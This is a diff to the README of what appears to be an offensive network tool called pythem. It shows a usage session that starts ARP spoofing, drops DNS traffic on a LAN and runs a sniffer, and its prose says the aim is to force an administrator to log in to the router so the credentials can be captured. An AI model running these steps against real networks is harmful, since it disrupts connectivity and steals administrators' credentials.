@@ -112,7 +112,7 @@
 
 ##Overthrow the DNS of LAN range/IP address
 
-> It can be quite useful overthrow the DNS to force the administrator to connect with his credentials to the HTTP server of the router to check what's happening while the sniffer 80 is running kk.
+> Can be useful overthrow the DNS to force the administrator connection with his credentials in the HTTP server of the router to check what's happening while the sniffer is running kk.
 
 ```
 pythem> set interface wlan0
@@ -123,6 +123,7 @@ pythem> arpspoof start
 [+] ARP spoofing initialized.
 pythem> dos dnsdrop
 [+] Man-in-the-middle DNS drop initialized.
+pythem> sniff core
 ```
 
 ##Redirect all possible DNS queries to host
